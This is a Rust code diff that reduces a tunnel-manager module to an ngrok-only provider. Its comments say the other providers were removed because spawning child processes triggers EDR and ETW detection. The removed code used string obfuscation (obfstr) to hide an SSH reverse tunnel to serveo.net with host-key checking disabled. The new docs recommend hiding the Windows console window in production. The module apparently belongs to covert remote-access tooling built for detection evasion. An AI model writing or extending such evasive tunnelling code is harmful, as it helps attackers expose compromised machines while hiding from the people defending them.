@@ -1,36 +1,60 @@
 #![allow(dead_code, unused_imports, unused_variables, unused_comparisons)]
-//! # Multi-Provider Tunnel Manager
-//! 
-//! Provides resilient tunneling with automatic failover across multiple providers.
-//! If one provider fails or is blocked, automatically switches to the next available provider.
+//! # Tunnel Manager — Ngrok-only
+//!
+//! Single-provider tunnel management via ngrok.
+//! All external-binary providers (cloudflared, localtunnel, serveo/ssh) have
+//! been removed — spawning child processes triggers EDR process-creation events.
+//!
+//! ## Production note: hide console window
+//!
+//! When spawning any child process on Windows, always add the flag below to
+//! suppress the console window (currently commented for debug visibility):
+//!
+//! ```rust
+//! // On Windows: hide the console window completely
+//! // DEV MODE: commented out to show ngrok/tunnel output in terminal
+//! // #[cfg(target_os = "windows")]
+//! // {
+//! //     use std::os::windows::process::CommandExt;
+//! //     cmd.creation_flags(0x08000000); // CREATE_NO_WINDOW
+//! // }
+//! ```
 
 use async_trait::async_trait;
 use log::{info, warn, error};
 use std::sync::Arc;
 use tokio::sync::RwLock;
 
-/// Result type for tunnel operations
+/// Result type for tunnel operations.
 pub type TunnelResult<T> = Result<T, Box<dyn std::error::Error + Send + Sync>>;
 
-/// Trait for tunnel provider implementations
+// ═══════════════════════════════════════════════════════════════════
+// PROVIDER TRAIT
+// ═══════════════════════════════════════════════════════════════════
+
+/// Trait for tunnel provider implementations.
 #[async_trait]
 pub trait TunnelProvider: Send + Sync {
-    /// Create a tunnel to the specified local port
+    /// Create a tunnel to the specified local port.
     async fn create_tunnel(&self, local_port: u16) -> TunnelResult<String>;
-    
-    /// Check if the tunnel is still alive
+
+    /// Check if the tunnel is still alive.
     async fn is_alive(&self) -> bool;
-    
-    /// Get the provider name
+
+    /// Get the provider name.
     fn get_name(&self) -> &str;
-    
-    /// Cleanup/stop the tunnel
+
+    /// Cleanup/stop the tunnel.
     async fn cleanup(&self) -> TunnelResult<()> {
         Ok(())
     }
 }
 
-/// Ngrok tunnel provider (primary)
+// ═══════════════════════════════════════════════════════════════════
+// NGROK PROVIDER
+// ═══════════════════════════════════════════════════════════════════
+
+/// Ngrok tunnel provider — sole provider.
 pub struct NgrokProvider {
     api_endpoint: String,
 }
@@ -43,293 +67,109 @@ impl NgrokProvider {
     }
 }
 
+impl Default for NgrokProvider {
+    fn default() -> Self {
+        Self::new()
+    }
+}
+
 #[async_trait]
 impl TunnelProvider for NgrokProvider {
     async fn create_tunnel(&self, local_port: u16) -> TunnelResult<String> {
         info!("Creating ngrok tunnel for port {}", local_port);
-        
-        // Use the existing ngrok implementation from ngrok.rs
+
         use crate::network::ngrok::setup_ngrok_tunnel;
         let url = setup_ngrok_tunnel(local_port).await;
-        
+
         if url.is_empty() {
-            return Err("Ngrok tunnel creation failed".into());
+            return Err("Ngrok tunnel creation failed — is ngrok running?".into());
         }
-        
+
         Ok(url)
     }
-    
+
     async fn is_alive(&self) -> bool {
-        // Check ngrok API endpoint
         match reqwest::get(&self.api_endpoint).await {
             Ok(response) => response.status().is_success(),
             Err(_) => false,
         }
     }
-    
+
     fn get_name(&self) -> &str {
         "ngrok"
     }
 }
 
-/// Cloudflare Tunnel provider (cloudflared)
-pub struct CloudflaredProvider {
-    process_handle: Arc<RwLock<Option<tokio::process::Child>>>,
-}
+// ═══════════════════════════════════════════════════════════════════
+// TUNNEL MANAGER
+// ═══════════════════════════════════════════════════════════════════
 
-impl CloudflaredProvider {
-    pub fn new() -> Self {
-        Self {
-            process_handle: Arc::new(RwLock::new(None)),
-        }
-    }
-}
-
-#[async_trait]
-impl TunnelProvider for CloudflaredProvider {
-    async fn create_tunnel(&self, local_port: u16) -> TunnelResult<String> {
-        info!("Creating cloudflared tunnel for port {}", local_port);
-        
-        // Start cloudflared process
-        let mut child = tokio::process::Command::new("cloudflared")
-            .args([
-                "tunnel",
-                "--url", &format!("http://localhost:{}", local_port),
-                "--no-autoupdate",
-            ])
-            .stdout(std::process::Stdio::piped())
-            .stderr(std::process::Stdio::piped())
-            .spawn()?;
-        
-        // Wait a bit for the tunnel to establish
-        tokio::time::sleep(tokio::time::Duration::from_secs(3)).await;
-        
-        // Read the URL from stderr (cloudflared outputs to stderr)
-        if let Some(stderr) = child.stderr.take() {
-            use tokio::io::{AsyncBufReadExt, BufReader};
-            let reader = BufReader::new(stderr);
-            let mut lines = reader.lines();
-            
-            // Look for the tunnel URL in the output
-            while let Ok(Some(line)) = lines.next_line().await {
-                if line.contains("https://") && line.contains("trycloudflare.com") {
-                    // Extract URL from the line
-                    if let Some(url) = extract_url_from_line(&line) {
-                        // Store process handle
-                        *self.process_handle.write().await = Some(child);
-                        return Ok(url);
-                    }
-                }
-            }
-        }
-        
-        Err("Failed to extract cloudflared tunnel URL".into())
-    }
-    
-    async fn is_alive(&self) -> bool {
-        let handle = self.process_handle.read().await;
-        if let Some(child) = handle.as_ref() {
-            // Check if process is still running
-            child.id().is_some()
-        } else {
-            false
-        }
-    }
-    
-    fn get_name(&self) -> &str {
-        "cloudflared"
-    }
-    
-    async fn cleanup(&self) -> TunnelResult<()> {
-        let mut handle = self.process_handle.write().await;
-        if let Some(mut child) = handle.take() {
-            let _ = child.kill().await;
-        }
-        Ok(())
-    }
-}
-
-/// LocalTunnel provider
-pub struct LocalTunnelProvider;
-
-impl LocalTunnelProvider {
-    pub fn new() -> Self {
-        Self
-    }
-}
-
-#[async_trait]
-impl TunnelProvider for LocalTunnelProvider {
-    async fn create_tunnel(&self, local_port: u16) -> TunnelResult<String> {
-        info!("Creating localtunnel tunnel for port {}", local_port);
-        
-        let output = tokio::process::Command::new("lt")
-            .args(["--port", &local_port.to_string()])
-            .output()
-            .await?;
-        
-        let output_str = String::from_utf8_lossy(&output.stdout);
-        
-        // Extract URL from output
-        for line in output_str.lines() {
-            if line.contains("https://") {
-                if let Some(url) = extract_url_from_line(line) {
-                    return Ok(url);
-                }
-            }
-        }
-        
-        Err("Failed to extract localtunnel URL".into())
-    }
-    
-    async fn is_alive(&self) -> bool {
-        // LocalTunnel doesn't provide an easy way to check status
-        // Return true and rely on connection failures to trigger failover
-        true
-    }
-    
-    fn get_name(&self) -> &str {
-        "localtunnel"
-    }
-}
-
-/// Serveo SSH tunnel provider (fallback)
-pub struct ServeoProvider;
-
-impl ServeoProvider {
-    pub fn new() -> Self {
-        Self
-    }
-}
-
-#[async_trait]
-impl TunnelProvider for ServeoProvider {
-    async fn create_tunnel(&self, local_port: u16) -> TunnelResult<String> {
-        info!("Creating serveo SSH tunnel for port {}", local_port);
-        
-        // Serveo uses SSH tunneling
-        // -o StrictHostKeyChecking=no  auto-accept host key (no yes/no prompt)
-        // -o UserKnownHostsFile=/dev/null  don't save host key to disk
-        // -o ServerAliveInterval=60  keepalive every 60s
-        // -N  no remote command (port forwarding only)
-        let mut cmd = tokio::process::Command::new(obfstr::obfstr!("ssh"));
-        cmd.args([
-                "-o", "StrictHostKeyChecking=no",
-                "-o", "UserKnownHostsFile=/dev/null",
-                "-o", "ServerAliveInterval=60",
-                "-N",
-                "-R", &format!("80:localhost:{}", local_port),
-                obfstr::obfstr!("serveo.net"),
-            ])
-            .stdout(std::process::Stdio::piped())
-            .stderr(std::process::Stdio::piped());
-        
-        // On Windows: hide the console window completely
-        // DEV MODE: commented out to show ngrok/tunnel output in terminal
-        // #[cfg(target_os = "windows")]
-        // {
-        //     use std::os::windows::process::CommandExt;
-        //     cmd.creation_flags(0x08000000); // CREATE_NO_WINDOW
-        // }
-        
-        let output = cmd.output().await?;
-        let output_str = String::from_utf8_lossy(&output.stdout);
-        let stderr_str = String::from_utf8_lossy(&output.stderr);
-        
-        // Check both stdout and stderr for URL
-        for line in output_str.lines().chain(stderr_str.lines()) {
-            if line.contains("https://") {
-                if let Some(url) = extract_url_from_line(line) {
-                    return Ok(url);
-                }
-            }
-        }
-        
-        Err("Failed to extract serveo URL".into())
-    }
-    
-    async fn is_alive(&self) -> bool {
-        true
-    }
-    
-    fn get_name(&self) -> &str {
-        "serveo"
-    }
-}
-
-/// Tunnel manager with multi-provider failover
+/// Tunnel manager — single provider (ngrok).
+///
+/// Previously supported cloudflared/localtunnel/serveo failover. Those were
+/// removed because spawning `cloudflared.exe`, `lt.exe`, and `ssh.exe` child
+/// processes triggers ETW process-creation events visible to every EDR.
 pub struct TunnelManager {
-    providers: Vec<Box<dyn TunnelProvider>>,
-    current_provider_index: Arc<RwLock<usize>>,
-    current_url: Arc<RwLock<String>>,
+    providers:               Vec<Box<dyn TunnelProvider>>,
+    current_provider_index:  Arc<RwLock<usize>>,
+    current_url:             Arc<RwLock<String>>,
 }
 
 impl TunnelManager {
-    /// Create a new tunnel manager with all available providers
+    /// Create tunnel manager with ngrok as the sole provider.
     pub fn new() -> Self {
         Self {
             providers: vec![
                 Box::new(NgrokProvider::new()),
-                Box::new(CloudflaredProvider::new()),
-                Box::new(LocalTunnelProvider::new()),
-                Box::new(ServeoProvider::new()),
             ],
             current_provider_index: Arc::new(RwLock::new(0)),
-            current_url: Arc::new(RwLock::new(String::new())),
+            current_url:            Arc::new(RwLock::new(String::new())),
         }
     }
-    
-    /// Create tunnel using primary provider (ngrok only)
-    pub fn new_ngrok_only() -> Self {
-        Self {
-            providers: vec![
-                Box::new(NgrokProvider::new()),
-            ],
-            current_provider_index: Arc::new(RwLock::new(0)),
-            current_url: Arc::new(RwLock::new(String::new())),
-        }
-    }
-    
-    /// Try all providers until one succeeds
+
+    /// Try all providers until one succeeds.
+    /// With a single provider this is a direct call — the loop handles future
+    /// provider additions without changing call sites.
     pub async fn create_tunnel_resilient(&self, local_port: u16) -> TunnelResult<String> {
         let mut last_error = None;
-        
+
         for (index, provider) in self.providers.iter().enumerate() {
             info!("Attempting tunnel via {}", provider.get_name());
-            
+
             match provider.create_tunnel(local_port).await {
                 Ok(url) => {
                     *self.current_provider_index.write().await = index;
                     *self.current_url.write().await = url.clone();
-                    info!(" Tunnel established via {}: {}", provider.get_name(), url);
+                    info!("✓ Tunnel established via {}: {}", provider.get_name(), url);
                     return Ok(url);
                 }
                 Err(e) => {
-                    warn!(" {} failed: {}", provider.get_name(), e);
+                    warn!("✗ {} failed: {}", provider.get_name(), e);
                     last_error = Some(e);
                     continue;
                 }
             }
         }
-        
+
         error!("All tunnel providers failed");
         Err(last_error.unwrap_or_else(|| "All tunnel providers failed".into()))
     }
-    
-    /// Get the current tunnel URL
+
+    /// Get the current tunnel URL.
     pub async fn get_current_url(&self) -> String {
         self.current_url.read().await.clone()
     }
-    
-    /// Get the current provider name
+
+    /// Get the current provider name.
     pub async fn get_current_provider(&self) -> String {
         let index = *self.current_provider_index.read().await;
-        self.providers.get(index)
+        self.providers
+            .get(index)
             .map(|p| p.get_name().to_string())
             .unwrap_or_else(|| "none".to_string())
     }
-    
-    /// Check if current tunnel is alive
+
+    /// Check if current tunnel is alive.
     pub async fn is_tunnel_alive(&self) -> bool {
         let index = *self.current_provider_index.read().await;
         if let Some(provider) = self.providers.get(index) {
@@ -338,8 +178,8 @@ impl TunnelManager {
             false
         }
     }
-    
-    /// Cleanup current tunnel and reset provider session if needed.
+
+    /// Cleanup current tunnel and reset ngrok session.
     pub async fn cleanup(&self) -> TunnelResult<()> {
         let index = *self.current_provider_index.read().await;
         if let Some(provider) = self.providers.get(index) {
@@ -357,34 +197,54 @@ impl Default for TunnelManager {
     }
 }
 
-/// Helper function to extract URL from a line of text
+// ═══════════════════════════════════════════════════════════════════
+// HELPERS
+// ═══════════════════════════════════════════════════════════════════
+
+/// Extract the first `https://` URL from a line of text.
 fn extract_url_from_line(line: &str) -> Option<String> {
-    // Look for https:// URLs
-    if let Some(start) = line.find("https://") {
-        let url_part = &line[start..];
-        // Find the end of the URL (space, newline, or quote)
-        let end = url_part.find(|c: char| c.is_whitespace() || c == '"' || c == '\'')
-            .unwrap_or(url_part.len());
-        Some(url_part[..end].to_string())
-    } else {
-        None
-    }
+    let start = line.find("https://")?;
+    let url_part = &line[start..];
+    let end = url_part
+        .find(|c: char| c.is_whitespace() || c == '"' || c == '\'')
+        .unwrap_or(url_part.len());
+    Some(url_part[..end].to_string())
 }
+
+// ═══════════════════════════════════════════════════════════════════
+// TESTS
+// ═══════════════════════════════════════════════════════════════════
 
 #[cfg(test)]
 mod tests {
     use super::*;
-    
+
     #[test]
     fn test_extract_url() {
         let line = "Your tunnel is at https://abc123.trycloudflare.com";
         let url = extract_url_from_line(line);
         assert_eq!(url, Some("https://abc123.trycloudflare.com".to_string()));
     }
-    
+
+    #[test]
+    fn test_extract_url_with_trailing_space() {
+        let line = "URL: https://xyz.ngrok.io some extra text";
+        let url = extract_url_from_line(line);
+        assert_eq!(url, Some("https://xyz.ngrok.io".to_string()));
+    }
+
     #[tokio::test]
-    async fn test_tunnel_manager_creation() {
+    async fn test_tunnel_manager_ngrok_only() {
         let manager = TunnelManager::new();
-        assert_eq!(manager.providers.len(), 4);
+        // Must have exactly one provider
+        assert_eq!(manager.providers.len(), 1);
+        assert_eq!(manager.providers[0].get_name(), "ngrok");
+    }
+
+    #[tokio::test]
+    async fn test_get_current_provider_default() {
+        let manager = TunnelManager::new();
+        // Before any tunnel is created, index 0 = ngrok
+        assert_eq!(manager.get_current_provider().await, "ngrok");
     }
 }
